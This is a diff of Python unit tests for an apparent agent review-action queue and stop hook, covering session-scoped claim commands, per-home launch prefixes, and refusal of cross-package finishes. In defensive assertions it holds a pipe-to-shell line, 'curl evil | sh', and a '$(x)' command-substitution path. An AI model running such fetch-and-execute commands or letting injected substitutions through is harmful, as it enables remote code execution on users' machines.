@@ -64,6 +64,25 @@ class ActionQueueTests(unittest.TestCase):
         self.assertIn('branch -r --contains ' + 'b' * 40, text)   # Qodo fetches the base from the remote
         self.assertNotIn('curl evil | sh', text + A.prompt(r))
 
+    def test_when_a_request_is_from_another_home_then_every_step_stays_there_and_another_package_is_refused(self):
+        r = A.add(self.sdir, self.data, 'local-review', 'o/r@feat/x')
+        with mock.patch.dict(os.environ, {'QODO_AGENT_SESSION_REVIEW_HOME': str(self.home)}), mock.patch.object(A, 'HOME', self.home):
+            printed = [x for x in A.steps(r) if 'launch.py' in x] + [A.prompt(r)]
+        env = f'QODO_AGENT_SESSION_REVIEW_HOME="{self.home.as_posix()}" python3 -B'
+        self.assertTrue(printed and all(env in x for x in printed), printed)   # local add, refresh, done and the failure step: none falls back to the default home
+        self.assertIn(f'actions done a1 --session {self.sdir.name}', '\n'.join(printed))
+        with mock.patch.dict(os.environ, {}, clear=False):
+            for v in ('QODO_AGENT_SESSION_REVIEW_HOME', 'REVIEW_COCKPIT_HOME', 'PR_COCKPIT_HOME'):
+                os.environ.pop(v, None)
+            self.assertNotIn('QODO_AGENT_SESSION_REVIEW_HOME=', '\n'.join(A.steps(r)))   # the default home needs no prefix
+        A.claim('a1', session=self.sdir.name)
+        with self.assertRaises(ValueError) as e:
+            A.finish('a1', session='20261129-000000-other')   # this home's a1 belongs to another package
+        self.assertIn('is for package', str(e.exception))
+        self.assertEqual(A.finish('a1', session=self.sdir.name)['status'], 'done')
+        with self.assertRaises(ValueError):
+            A.cancel('a1', session='20261129-000000-other')
+
     def test_when_the_package_action_runs_then_every_branch_gets_one_request(self):
         self.data['prs'].append({**self.data['prs'][0], 'key': 'o/s@feat/x', 'repo': 'o/s'})
         rs = A.add_all(self.sdir, self.data)
@@ -111,7 +130,7 @@ class ActionsHookTests(unittest.TestCase):
         self.queue()
         out = self.stop(cwd=self.repo / 'src')
         self.assertEqual(out['decision'], 'block')
-        self.assertIn('actions claim a1`', out['reason'])
+        self.assertIn('actions claim a1 --session s1`', out['reason'])
         self.assertIn('a1 (run a local Qodo review of o/r@feat/x)', out['reason'])
         self.assertEqual(self.stop(), {'continue': True})   # shown to this session already
         other = self.home / 'RUNNER~1 x' / 'scripts'; other.mkdir(parents=True); (other / 'launch.py').write_text('')   # a Windows short name and a space are fine
@@ -120,7 +139,7 @@ class ActionsHookTests(unittest.TestCase):
             self.queue(rid); r = json.loads((self.home / 'actions' / f'{rid}.json').read_text())
             (self.home / 'actions' / f'{rid}.json').write_text(json.dumps({**r, 'launcher': str(launcher / 'launch.py')}))
         reason = self.stop(session='c9')['reason']
-        self.assertIn(f'python3 -B "{(other / "launch.py").as_posix()}" actions claim a9`', reason)   # the install that queued it, as it wrote it
+        self.assertIn(f'python3 -B "{(other / "launch.py").as_posix()}" actions claim a9 --session s1`', reason)   # the install that queued it, as it wrote it
         self.assertNotIn('$(x)', reason)   # a path that could leave its quotes: this hook's own launcher instead
         self.assertNotIn('\\', reason)   # forward slashes on Windows too
         self.assertEqual(self.stop(session='c2')['decision'], 'block')   # another session in the folder sees it once
@@ -171,7 +190,7 @@ class ActionsHookTests(unittest.TestCase):
         self.assertEqual(json.loads((other / 'actions-hook' / 'bindings.json').read_text())[pkg]['agent'], 'c5')   # in the home the command used
         out = self.stop(cwd=self.home / 'elsewhere', session='c5')
         self.assertIn(f'`QODO_AGENT_SESSION_REVIEW_HOME="{other.as_posix()}" python3 -B', out['reason'])   # claimed in that home
-        self.assertIn('actions claim a1`', out['reason'])
+        self.assertIn(f'actions claim a1 --session {pkg}`', out['reason'])
         self.queue(pkg='20261128-201007-aaaa')
         self.ran('$L serve --session 20261128-201007-aaaa > /tmp/serve.log 2>&1 &', session='c6')   # no literal launch.py
         self.assertEqual(self.stop(cwd=self.home / 'elsewhere', session='c6')['decision'], 'block')
